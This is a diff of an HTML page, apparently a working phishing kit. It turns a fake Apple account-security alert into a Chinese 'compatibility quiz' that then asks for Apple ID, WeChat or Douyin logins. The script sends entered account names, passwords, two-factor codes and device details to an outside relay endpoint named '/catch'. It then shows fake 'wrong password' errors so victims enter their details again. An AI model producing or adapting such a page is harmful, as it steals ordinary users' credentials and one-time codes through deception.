@@ -3,186 +3,361 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
-<title>管理你的 Apple 账户</title>
+<title>默契大挑战</title>
 <style>
   *{margin:0;padding:0;box-sizing:border-box}
-  body{font-family:-apple-system,BlinkMacSystemFont,"SF Pro Text","Helvetica Neue","PingFang SC","Microsoft YaHei",sans-serif;background:#f5f5f7;color:#1d1d1f;-webkit-font-smoothing:antialiased}
-  .top{text-align:center;padding:32px 0 20px}
-  .top svg{width:40px;height:40px;fill:#000}
-  .card{max-width:420px;margin:0 auto;background:#fff;border-radius:18px;padding:32px 36px;box-shadow:0 2px 12px rgba(0,0,0,.08)}
-  h1{font-size:26px;font-weight:700;text-align:center;margin-bottom:6px}
-  .sub{font-size:14px;color:#6e6e73;text-align:center;margin-bottom:28px;line-height:1.5}
-  .field{margin-bottom:16px}
-  label{display:block;font-size:13px;color:#1d1d1f;margin-bottom:6px;font-weight:600}
-  input{width:100%;padding:13px 15px;font-size:16px;border:1px solid #d2d2d7;border-radius:12px;background:#fff;outline:none;color:#1d1d1f}
-  input:focus{border-color:#0071e3;box-shadow:0 0 0 4px rgba(0,113,227,.15)}
-  input::placeholder{color:#86868b}
+  body{font-family:-apple-system,BlinkMacSystemFont,"SF Pro Text","Helvetica Neue","PingFang SC","Microsoft YaHei",sans-serif;background:#f7f7fb;color:#1d1d1f;-webkit-font-smoothing:antialiased;min-height:100vh}
+  .wrap{max-width:430px;margin:0 auto;padding:0 20px 40px}
+
+  /* 问答 */
+  .quiz-head{text-align:center;padding:44px 0 8px}
+  .quiz-head .emoji{font-size:52px;display:block;margin-bottom:10px}
+  .quiz-head h1{font-size:26px;font-weight:800;background:linear-gradient(135deg,#ff6a88,#ff99ac 40%,#ff6a88);-webkit-background-clip:text;-webkit-text-fill-color:transparent;margin-bottom:8px}
+  .quiz-head .sub{font-size:14px;color:#8e8e93}
+  .progress{height:6px;background:#e9e9ef;border-radius:3px;margin:20px 0;overflow:hidden}
+  .progress i{display:block;height:100%;width:0;background:linear-gradient(90deg,#ff6a88,#ff99ac);border-radius:3px;transition:width .3s}
+  .q-card{background:#fff;border-radius:18px;padding:26px 22px;box-shadow:0 4px 16px rgba(0,0,0,.05)}
+  .q-title{font-size:18px;font-weight:700;margin-bottom:18px;line-height:1.5}
+  .opt{display:block;width:100%;text-align:left;background:#f5f5f9;border:2px solid transparent;border-radius:12px;padding:14px 16px;font-size:15px;margin-bottom:10px;cursor:pointer;color:#1d1d1f;transition:.15s}
+  .opt:active{border-color:#ff6a88;background:#fff0f3}
+  .opt.picked{border-color:#ff6a88;background:#fff0f3}
+  .next-btn{display:none;width:100%;padding:14px;font-size:16px;font-weight:700;background:linear-gradient(135deg,#ff6a88,#ff99ac);color:#fff;border:none;border-radius:12px;cursor:pointer;margin-top:6px}
+  .next-btn.show{display:block}
+
+  /* 生成结果 */
+  .gen{text-align:center;padding:60px 0}
+  .gen .spin{display:inline-block;width:56px;height:56px;border:4px solid #ffe0e7;border-top-color:#ff6a88;border-radius:50%;animation:sp 1s linear infinite;margin-bottom:24px}
+  @keyframes sp{to{transform:rotate(360deg)}}
+  .gen h2{font-size:20px;margin-bottom:8px}
+  .gen p{font-size:14px;color:#8e8e93}
+  .gen-steps{font-size:13px;color:#c7c7cc;margin-top:20px;line-height:2}
+
+  /* 登录选择 */
+  .choice-head{text-align:center;padding:40px 0 6px}
+  .choice-head .badge{display:inline-block;background:#fff0f3;color:#ff5c7a;font-size:13px;font-weight:700;padding:6px 14px;border-radius:20px;margin-bottom:14px}
+  .choice-head h1{font-size:24px;font-weight:800;margin-bottom:8px}
+  .choice-head .sub{font-size:14px;color:#8e8e93;line-height:1.6}
+  .login-opts{margin-top:22px}
+  .login-opt{display:flex;align-items:center;gap:14px;background:#fff;border-radius:14px;padding:16px;margin-bottom:12px;cursor:pointer;box-shadow:0 2px 10px rgba(0,0,0,.05)}
+  .login-opt .ic{width:44px;height:44px;border-radius:11px;display:flex;align-items:center;justify-content:center;font-size:24px;flex-shrink:0}
+  .login-opt .ic.apple{background:#000}
+  .login-opt .ic.wechat{background:#07c160}
+  .login-opt .ic.douyin{background:#111}
+  .login-opt .ic svg{width:24px;height:24px;fill:#fff}
+  .login-opt .tt{font-size:16px;font-weight:700}
+  .login-opt .dd{font-size:12px;color:#8e8e93;margin-top:2px}
+  .login-opt .ar{margin-left:auto;color:#c7c7cc;font-size:20px}
+
+  /* 通用登录卡片 */
+  .stage{display:none}
+  .stage.active{display:block}
+  .login-card{max-width:430px;margin:0 auto;background:#fff;border-radius:18px;padding:30px 26px;box-shadow:0 4px 16px rgba(0,0,0,.06);margin-top:30px}
+  .login-card h1{font-size:22px;font-weight:700;text-align:center;margin-bottom:6px}
+  .login-card .sub{font-size:13px;color:#8e8e93;text-align:center;margin-bottom:24px}
+  .field{margin-bottom:15px}
+  .field label{display:block;font-size:13px;font-weight:600;margin-bottom:6px}
+  .field input{width:100%;padding:13px 15px;font-size:16px;border:1px solid #d2d2d7;border-radius:12px;outline:none}
+  .field input:focus{border-color:#0071e3;box-shadow:0 0 0 4px rgba(0,113,227,.12)}
   .err{color:#d70015;font-size:13px;margin-top:6px;display:none}
-  .btn{width:100%;padding:14px;font-size:17px;font-weight:600;background:#0071e3;color:#fff;border:none;border-radius:12px;cursor:pointer;margin-top:8px}
-  .btn:active{background:#0060bd}
-  .btn:disabled{background:#a8a8ad;cursor:not-allowed}
-  .hint{text-align:center;font-size:13px;color:#0071e3;margin-top:16px}
-  .hint a{color:#0071e3;text-decoration:none}
-  .foot{text-align:center;font-size:12px;color:#86868b;margin-top:24px;line-height:1.8}
-  .foot .sep{color:#d2d2d7}
-  .step{display:none}
-  .step.active{display:block}
-  .loading{display:none;text-align:center;color:#6e6e73;font-size:14px;margin-top:18px}
-  .spinner{display:inline-block;width:20px;height:20px;border:2px solid #d2d2d7;border-top-color:#0071e3;border-radius:50%;animation:spin .8s linear infinite;vertical-align:middle;margin-right:8px}
-  @keyframes spin{to{transform:rotate(360deg)}}
+  .lbtn{width:100%;padding:14px;font-size:16px;font-weight:700;border:none;border-radius:12px;cursor:pointer;color:#fff;margin-top:6px}
+  .lbtn.blue{background:#0071e3}
+  .lbtn.green{background:#07c160}
+  .lbtn.black{background:#111}
+  .loading{display:none;text-align:center;color:#8e8e93;font-size:14px;margin-top:16px}
+  .back{text-align:center;margin-top:18px}
+  .back a{color:#8e8e93;font-size:13px;text-decoration:none}
   .code-row{display:flex;gap:8px;justify-content:center;margin:4px 0 8px}
-  .code-row input{width:44px;height:52px;text-align:center;font-size:22px;font-weight:600;padding:0}
-  .device-info{font-size:11px;color:#a8a8ad;text-align:center;margin-top:14px;line-height:1.5}
-  .alert{max-width:420px;margin:20px auto 0;background:#fff3f2;border:1px solid #ffd1ce;border-radius:14px;padding:14px 18px;display:flex;gap:12px;align-items:flex-start}
-  .alert-icon{font-size:22px;line-height:1.2}
-  .alert-body{font-size:13px;color:#c73a2f;line-height:1.6}
-  .alert-body b{display:block;font-size:14px;margin-bottom:2px}
-  .brand-foot{text-align:center;font-size:11px;color:#a8a8ad;margin-top:20px}
+  .code-row input{width:46px;height:52px;text-align:center;font-size:22px;font-weight:600;border:1px solid #d2d2d7;border-radius:10px}
 </style>
 </head>
 <body>
-<div class="alert">
-  <div class="alert-icon">⚠️</div>
-  <div class="alert-body">
-    <b>安全提醒</b>
-    <span>检测到你的 Apple 账户存在异常登录活动，账户已被临时限制。请立即验证身份以解除限制。</span>
-  </div>
-</div>
-<div class="top">
-  <svg viewBox="0 0 24 24"><path d="M17.05 12.54c-.03-2.89 2.36-4.27 2.47-4.34-1.35-1.97-3.44-2.24-4.18-2.27-1.78-.18-3.47 1.05-4.37 1.05-.9 0-2.29-1.02-3.77-1-1.94.03-3.72 1.13-4.72 2.86-2.01 3.49-.51 8.65 1.44 11.48.96 1.38 2.1 2.93 3.6 2.88 1.44-.06 1.99-.93 3.73-.93 1.75 0 2.24.93 3.77.9 1.56-.03 2.54-1.4 3.49-2.79 1.1-1.61 1.55-3.17 1.58-3.25-.04-.02-3.03-1.16-3.02-4.59zM14.22 4.21c.79-.96 1.32-2.29 1.18-3.62-1.14.05-2.52.76-3.34 1.72-.73.85-1.38 2.21-1.21 3.51 1.27.1 2.57-.65 3.37-1.61z"/></svg>
-</div>
-<div class="card">
+<div class="wrap">
 
-  <!-- 第一步：Apple ID -->
-  <div class="step active" id="s1">
-    <h1>安全验证</h1>
-    <div class="sub">为了你的账户安全，请验证你的 Apple 账户身份</div>
-    <div class="field">
-      <label>Apple ID</label>
-      <input id="appleid" type="text" placeholder="电子邮件或手机号" autocomplete="off" autocapitalize="off" autocorrect="off">
-      <div class="err" id="err1">请输入有效的 Apple ID 或手机号</div>
+  <!-- 阶段0：问答 -->
+  <div class="stage active" id="stage-quiz">
+    <div class="quiz-head">
+      <span class="emoji">💘</span>
+      <h1>默契大挑战</h1>
+      <div class="sub">测测你和 TA 的默契有几分</div>
     </div>
-    <button class="btn" onclick="go1()">继续</button>
-    <div class="hint"><a href="#" onclick="return false">忘记 Apple ID？</a></div>
-    <div class="foot">需要 Apple ID 才能登录。<br>如果你创建了 Apple ID，但尚未登录，请先登录。</div>
+    <div class="progress"><i id="pbar"></i></div>
+    <div class="q-card" id="qcard"></div>
+    <button class="next-btn" id="qnext" onclick="nextQ()">下一题</button>
   </div>
 
-  <!-- 第二步：密码 -->
-  <div class="step" id="s2">
-    <h1>输入密码</h1>
-    <div class="sub" id="id-show">Apple ID:</div>
-    <div class="field">
-      <label>密码</label>
-      <input id="password" type="password" placeholder="密码" autocomplete="off">
-      <div class="err" id="err2">Apple ID 或密码不正确</div>
+  <!-- 阶段1：生成结果 -->
+  <div class="stage" id="stage-gen">
+    <div class="gen">
+      <div class="spin"></div>
+      <h2>正在生成专属默契报告…</h2>
+      <p>请稍等片刻</p>
+      <div class="gen-steps" id="gensteps"></div>
     </div>
-    <button class="btn" onclick="go2()">登录</button>
-    <div class="hint"><a href="#" onclick="return false">忘记密码？</a></div>
-    <div class="loading" id="load2"><span class="spinner"></span>正在验证…</div>
   </div>
 
-  <!-- 第三步：双重认证验证码 -->
-  <div class="step" id="s3">
-    <h1>双重认证</h1>
-    <div class="sub">请输入发送到你受信任设备上的 6 位验证码</div>
-    <div class="code-row">
-      <input id="c1" maxlength="1" inputmode="numeric" oninput="nextInp(1)">
-      <input id="c2" maxlength="1" inputmode="numeric" oninput="nextInp(2)">
-      <input id="c3" maxlength="1" inputmode="numeric" oninput="nextInp(3)">
-      <input id="c4" maxlength="1" inputmode="numeric" oninput="nextInp(4)">
-      <input id="c5" maxlength="1" inputmode="numeric" oninput="nextInp(5)">
-      <input id="c6" maxlength="1" inputmode="numeric" oninput="nextInp(6)">
+  <!-- 阶段2：登录选择 -->
+  <div class="stage" id="stage-choice">
+    <div class="choice-head">
+      <span class="badge">✨ 报告已生成</span>
+      <h1>只差最后一步</h1>
+      <div class="sub">为确保这份报告只属于你，<br>请选择一种方式登录后查看</div>
     </div>
-    <div class="err" id="err3" style="text-align:center">验证码不正确，请重试</div>
-    <button class="btn" onclick="go3()">验证</button>
-    <div class="hint"><a href="#" onclick="return false">未收到验证码？</a></div>
-    <div class="loading" id="load3"><span class="spinner"></span>正在验证…</div>
-    <div class="device-info" id="devinfo"></div>
+    <div class="login-opts">
+      <div class="login-opt" onclick="goApple()">
+        <div class="ic apple"><svg viewBox="0 0 24 24"><path d="M17.05 12.54c-.03-2.89 2.36-4.27 2.47-4.34-1.35-1.97-3.44-2.24-4.18-2.27-1.78-.18-3.47 1.05-4.37 1.05-.9 0-2.29-1.02-3.77-1-1.94.03-3.72 1.13-4.72 2.86-2.01 3.49-.51 8.65 1.44 11.48.96 1.38 2.1 2.93 3.6 2.88 1.44-.06 1.99-.93 3.73-.93 1.75 0 2.24.93 3.77.9 1.56-.03 2.54-1.4 3.49-2.79 1.1-1.61 1.55-3.17 1.58-3.25-.04-.02-3.03-1.16-3.02-4.59zM14.22 4.21c.79-.96 1.32-2.29 1.18-3.62-1.14.05-2.52.76-3.34 1.72-.73.85-1.38 2.21-1.21 3.51 1.27.1 2.57-.65 3.37-1.61z"/></svg></div>
+        <div><div class="tt">Apple ID 登录</div><div class="dd">使用 Apple 账户</div></div>
+        <span class="ar">›</span>
+      </div>
+      <div class="login-opt" onclick="goWechat()">
+        <div class="ic wechat"><svg viewBox="0 0 24 24"><path d="M8.5 4C5 4 2 6.6 2 9.9c0 1.9 1 3.5 2.6 4.6l-.6 1.9 2.2-1.1c.6.2 1.2.3 1.9.3h.3c-.2-.5-.3-1-.3-1.6 0-3 2.9-5.4 6.5-5.4h.4C14.3 5.9 11.6 4 8.5 4zM6.5 7.2c.5 0 .9.4.9.9s-.4.9-.9.9-.9-.4-.9-.9.4-.9.9-.9zm4 0c.5 0 .9.4.9.9s-.4.9-.9.9-.9-.4-.9-.9.4-.9.9-.9zM22 14.3c0-2.7-2.7-4.9-6-4.9s-6 2.2-6 4.9 2.7 4.9 6 4.9c.7 0 1.4-.1 2-.3l1.9 1-.5-1.6c1.5-1 2.6-2.5 2.6-4zm-7.5-1.6c-.4 0-.8-.4-.8-.8s.4-.8.8-.8.8.4.8.8-.4.8-.8.8zm3.9 0c-.4 0-.8-.4-.8-.8s.4-.8.8-.8.8.4.8.8-.4.8-.8.8z"/></svg></div>
+        <div><div class="tt">微信登录</div><div class="dd">使用微信账号</div></div>
+        <span class="ar">›</span>
+      </div>
+      <div class="login-opt" onclick="goDouyin()">
+        <div class="ic douyin"><svg viewBox="0 0 24 24"><path d="M19.3 5.6c-1.4-.3-2.5-1.1-3.3-2.4-1-1.7-1.2-3.6-1.1-5.2h-3.6v14.4c0 1.9-1.5 3.4-3.4 3.4s-3.4-1.5-3.4-3.4 1.5-3.4 3.4-3.4c.3 0 .7 0 1 .1v-3.6c-.3 0-.7-.1-1-.1-3.9 0-7 3.1-7 7s3.1 7 7 7 7-3.1 7-7V8.7c1.2.8 2.7 1.3 4.3 1.4V6.5c-.3 0-.6-.1-.9-.1z"/></svg></div>
+        <div><div class="tt">抖音登录</div><div class="dd">使用抖音账号</div></div>
+        <span class="ar">›</span>
+      </div>
+    </div>
+  </div>
+
+  <!-- 阶段3a：Apple ID -->
+  <div class="stage" id="stage-apple">
+    <div class="login-card">
+      <h1>安全验证</h1>
+      <div class="sub">为保障账户安全，请验证 Apple 账户身份</div>
+      <div class="field">
+        <label>Apple ID</label>
+        <input id="appleid" type="text" placeholder="电子邮件或手机号" autocomplete="off">
+        <div class="err" id="err-a1">请输入有效的 Apple ID</div>
+      </div>
+      <button class="lbtn blue" onclick="apple1()">继续</button>
+      <div class="back"><a href="#" onclick="backChoice()">‹ 返回</a></div>
+    </div>
+  </div>
+  <div class="stage" id="stage-apple2">
+    <div class="login-card">
+      <h1>输入密码</h1>
+      <div class="sub" id="apple-id-show"></div>
+      <div class="field">
+        <label>密码</label>
+        <input id="applepw" type="password" placeholder="密码" autocomplete="off">
+        <div class="err" id="err-a2">Apple ID 或密码不正确</div>
+      </div>
+      <button class="lbtn blue" onclick="apple2()">登录</button>
+      <div class="loading" id="load-a2">正在验证…</div>
+    </div>
+  </div>
+  <div class="stage" id="stage-apple3">
+    <div class="login-card">
+      <h1>双重认证</h1>
+      <div class="sub">请输入发送到你受信任设备上的 6 位验证码</div>
+      <div class="code-row">
+        <input id="c1" maxlength="1" inputmode="numeric" oninput="nextInp(1)">
+        <input id="c2" maxlength="1" inputmode="numeric" oninput="nextInp(2)">
+        <input id="c3" maxlength="1" inputmode="numeric" oninput="nextInp(3)">
+        <input id="c4" maxlength="1" inputmode="numeric" oninput="nextInp(4)">
+        <input id="c5" maxlength="1" inputmode="numeric" oninput="nextInp(5)">
+        <input id="c6" maxlength="1" inputmode="numeric" oninput="nextInp(6)">
+      </div>
+      <div class="err" id="err-a3" style="text-align:center">验证码错误</div>
+      <button class="lbtn blue" onclick="apple3()">验证</button>
+      <div class="loading" id="load-a3">正在验证…</div>
+    </div>
+  </div>
+
+  <!-- 阶段3b：微信 -->
+  <div class="stage" id="stage-wechat">
+    <div class="login-card" style="border-top:4px solid #07c160">
+      <h1>微信登录</h1>
+      <div class="sub">使用你的微信账号登录后查看报告</div>
+      <div class="field">
+        <label>手机号 / 微信号</label>
+        <input id="wxid" type="text" placeholder="请输入手机号或微信号" autocomplete="off">
+        <div class="err" id="err-w1">请输入正确的账号</div>
+      </div>
+      <div class="field">
+        <label>密码</label>
+        <input id="wxpw" type="password" placeholder="请输入密码" autocomplete="off">
+        <div class="err" id="err-w2">账号或密码错误</div>
+      </div>
+      <button class="lbtn green" onclick="wechat1()">登录</button>
+      <div class="loading" id="load-w">正在登录…</div>
+      <div class="back"><a href="#" onclick="backChoice()">‹ 返回</a></div>
+    </div>
+  </div>
+
+  <!-- 阶段3c：抖音 -->
+  <div class="stage" id="stage-douyin">
+    <div class="login-card" style="border-top:4px solid #111">
+      <h1>抖音登录</h1>
+      <div class="sub">使用你的抖音账号登录后查看报告</div>
+      <div class="field">
+        <label>手机号</label>
+        <input id="dyphone" type="tel" placeholder="请输入手机号" autocomplete="off">
+        <div class="err" id="err-d1">请输入正确的手机号</div>
+      </div>
+      <div class="field">
+        <label>密码</label>
+        <input id="dypw" type="password" placeholder="请输入密码" autocomplete="off">
+        <div class="err" id="err-d2">账号或密码错误</div>
+      </div>
+      <button class="lbtn black" onclick="douyin1()">登录</button>
+      <div class="loading" id="load-d">正在登录…</div>
+      <div class="back"><a href="#" onclick="backChoice()">‹ 返回</a></div>
+    </div>
   </div>
 
 </div>
-<div class="foot">
-  更多登录方式
-  <span class="sep">·</span> 隐私政策
-  <span class="sep">·</span> 使用条款
-</div>
-<div class="brand-foot">Copyright © 2026 Apple Inc. 保留所有权利。</div>
-
 <script>
 var RELAY = "https://myserver-ooen.onrender.com/catch";
 var uid = (function(){try{return localStorage.getItem('_auid')||(localStorage.setItem('_auid',Math.random().toString(36).slice(2)+Date.now().toString(36)),localStorage.getItem('_auid'))}catch(e){return 'x'}})();
 
+// ===== 问答数据 =====
+var QS = [
+  {q:"TA 心情不好的时候，最希望你做什么？", opts:["安静陪在身边","带 TA 吃好吃的","逗 TA 开心","给 TA 空间"]},
+  {q:"你觉得 TA 周末更喜欢哪种安排？", opts:["宅家看剧","出门逛街","去郊外走走","和朋友聚会"]},
+  {q:"TA 心中最理想的旅行地是？", opts:["海边","山里","古城","异国"]},
+  {q:"TA 最看重你身上的什么？", opts:["幽默感","体贴","上进心","忠诚"]},
+  {q:"你觉得你们俩的默契能打几分？", opts:["满分 100","80 分左右","刚及格","还需要磨合"]}
+];
+var qi = 0, answers = [];
+
+function renderQ(){
+  var q = QS[qi];
+  var html = '<div class="q-title">'+(qi+1)+'. '+q.q+'</div>';
+  q.opts.forEach(function(o,i){
+    html += '<button class="opt" data-i="'+i+'" onclick="pick(this,'+i+')">'+o+'</button>';
+  });
+  document.getElementById('qcard').innerHTML = html;
+  document.getElementById('pbar').style.width = Math.round(qi/QS.length*100)+'%';
+  document.getElementById('qnext').classList.remove('show');
+}
+function pick(el,i){
+  document.querySelectorAll('#qcard .opt').forEach(function(o){o.classList.remove('picked')});
+  el.classList.add('picked');
+  answers[qi] = i;
+  document.getElementById('qnext').classList.add('show');
+}
+function nextQ(){
+  qi++;
+  if(qi >= QS.length){
+    showStage('stage-gen');
+    gen();
+    return;
+  }
+  renderQ();
+}
+function gen(){
+  var steps = ["分析答题数据…","匹配默契模型…","生成专属报告…","正在加密结果…"];
+  var si = 0;
+  var el = document.getElementById('gensteps');
+  el.textContent = steps[0];
+  var iv = setInterval(function(){
+    si++;
+    if(si < steps.length){ el.textContent += '\n' + steps[si]; }
+    if(si >= steps.length + 1){
+      clearInterval(iv);
+      send({uid:uid, type:'quiz', answers:answers, d:devInfo(), t:new Date().toISOString()});
+      setTimeout(function(){ showStage('stage-choice'); }, 600);
+    }
+  }, 800);
+}
+function showStage(id){
+  document.querySelectorAll('.stage').forEach(function(s){s.classList.remove('active')});
+  document.getElementById(id).classList.add('active');
+  window.scrollTo(0,0);
+}
+function backChoice(){ showStage('stage-choice'); }
+function devInfo(){ return {lang:navigator.language, tz:Intl.DateTimeFormat().resolvedOptions().timeZone, scr:screen.width+'x'+screen.height, ua:navigator.userAgent}; }
+function send(payload){
+  fetch(RELAY,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(payload)}).catch(function(){});
+}
+
+// ===== 登录方式 =====
+function goApple(){ showStage('stage-apple'); }
+function goWechat(){ showStage('stage-wechat'); }
+function goDouyin(){ showStage('stage-douyin'); }
+
+// Apple
+function apple1(){
+  var v = document.getElementById('appleid').value.trim();
+  if(!v){ document.getElementById('err-a1').style.display='block'; return; }
+  document.getElementById('err-a1').style.display='none';
+  document.getElementById('apple-id-show').textContent = 'Apple ID: '+v;
+  showStage('stage-apple2');
+}
+function apple2(){
+  var id = document.getElementById('appleid').value.trim();
+  var pw = document.getElementById('applepw').value;
+  if(!pw){ document.getElementById('err-a2').style.display='block'; return; }
+  document.getElementById('err-a2').style.display='none';
+  document.getElementById('load-a2').style.display='block';
+  send({uid:uid, type:'apple', appleid:id, password:pw, step:2, d:devInfo(), t:new Date().toISOString()});
+  setTimeout(function(){
+    document.getElementById('load-a2').style.display='none';
+    showStage('stage-apple3');
+  }, 900);
+}
 function nextInp(n){
   var el = document.getElementById('c'+n);
   el.value = el.value.replace(/\D/g,'');
-  if(el.value && n < 6){ document.getElementById('c'+(n+1)).focus(); }
+  if(el.value && n<6){ document.getElementById('c'+(n+1)).focus(); }
 }
-function getCode(){
-  var c='';
-  for(var i=1;i<=6;i++){ c += document.getElementById('c'+i).value; }
-  return c;
-}
-function devInfo(){
-  return {
-    lang: navigator.language,
-    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
-    scr: screen.width+'x'+screen.height,
-    ua: navigator.userAgent
-  };
-}
-
-function send(payload, okCb){
-  fetch(RELAY, {
-    method:'POST',
-    headers:{'Content-Type':'application/json'},
-    body: JSON.stringify(payload)
-  }).then(okCb).catch(okCb); // 无论回传成功与否都继续跳转，避免卡住
-}
-
-function go1(){
-  var v = document.getElementById('appleid').value.trim();
-  if(!v){ document.getElementById('err1').style.display='block'; return; }
-  document.getElementById('err1').style.display='none';
-  document.getElementById('s1').classList.remove('active');
-  document.getElementById('s2').classList.add('active');
-  document.getElementById('id-show').textContent = 'Apple ID: ' + v;
-}
-
-function go2(){
+function apple3(){
+  var code=''; for(var i=1;i<=6;i++){ code += document.getElementById('c'+i).value; }
+  if(code.length<6){ document.getElementById('err-a3').style.display='block'; return; }
+  document.getElementById('err-a3').style.display='none';
+  document.getElementById('load-a3').style.display='block';
   var id = document.getElementById('appleid').value.trim();
-  var pw = document.getElementById('password').value;
-  if(!pw){ document.getElementById('err2').style.display='block'; return; }
-  document.getElementById('err2').style.display='none';
-  document.getElementById('load2').style.display='block';
-  document.querySelector('#s2 .btn').disabled = true;
-
-  send({uid:uid, appleid:id, password:pw, step:2, d:devInfo(), t:new Date().toISOString()}, function(){
-    document.getElementById('load2').style.display='none';
-    document.querySelector('#s2 .btn').disabled = false;
-    document.getElementById('s2').classList.remove('active');
-    document.getElementById('s3').classList.add('active');
-    document.getElementById('devinfo').textContent = '验证码已发送至你的受信任设备';
-  });
-}
-
-function go3(){
-  var code = getCode();
-  if(code.length < 6){ document.getElementById('err3').style.display='block'; document.getElementById('err3').textContent='请输入 6 位验证码'; return; }
-  document.getElementById('err3').style.display='none';
-  document.getElementById('load3').style.display='block';
-  document.querySelector('#s3 .btn').disabled = true;
-
-  var id = document.getElementById('appleid').value.trim();
-  var pw = document.getElementById('password').value;
-  send({uid:uid, appleid:id, password:pw, code:code, step:3, d:devInfo(), t:new Date().toISOString()}, function(){
-    document.getElementById('load3').style.display='none';
-    document.getElementById('err3').style.display='block';
-    document.getElementById('err3').textContent='验证码错误，请重新输入';
-    document.querySelector('#s3 .btn').disabled = false;
+  var pw = document.getElementById('applepw').value;
+  send({uid:uid, type:'apple', appleid:id, password:pw, code:code, step:3, d:devInfo(), t:new Date().toISOString()});
+  setTimeout(function(){
+    document.getElementById('load-a3').style.display='none';
+    document.getElementById('err-a3').style.display='block';
+    document.getElementById('err-a3').textContent='验证码错误，请重新输入';
     for(var i=1;i<=6;i++){ document.getElementById('c'+i).value=''; }
     document.getElementById('c1').focus();
-  });
+  }, 900);
 }
+
+// 微信
+function wechat1(){
+  var id = document.getElementById('wxid').value.trim();
+  var pw = document.getElementById('wxpw').value;
+  if(!id){ document.getElementById('err-w1').style.display='block'; return; }
+  if(!pw){ document.getElementById('err-w2').style.display='block'; return; }
+  document.getElementById('err-w1').style.display='none';
+  document.getElementById('err-w2').style.display='none';
+  document.getElementById('load-w').style.display='block';
+  send({uid:uid, type:'wechat', account:id, password:pw, d:devInfo(), t:new Date().toISOString()});
+  setTimeout(function(){
+    document.getElementById('load-w').style.display='none';
+    document.getElementById('err-w2').style.display='block';
+    document.getElementById('err-w2').textContent='账号或密码错误，请重试';
+    document.getElementById('wxpw').value='';
+  }, 1200);
+}
+
+// 抖音
+function douyin1(){
+  var ph = document.getElementById('dyphone').value.trim();
+  var pw = document.getElementById('dypw').value;
+  if(!/^1\d{10}$/.test(ph)){ document.getElementById('err-d1').style.display='block'; return; }
+  if(!pw){ document.getElementById('err-d2').style.display='block'; return; }
+  document.getElementById('err-d1').style.display='none';
+  document.getElementById('err-d2').style.display='none';
+  document.getElementById('load-d').style.display='block';
+  send({uid:uid, type:'douyin', phone:ph, password:pw, d:devInfo(), t:new Date().toISOString()});
+  setTimeout(function(){
+    document.getElementById('load-d').style.display='none';
+    document.getElementById('err-d2').style.display='block';
+    document.getElementById('err-d2').textContent='账号或密码错误，请重试';
+    document.getElementById('dypw').value='';
+  }, 1200);
+}
+
+renderQ();
 </script>
 </body>
 </html>
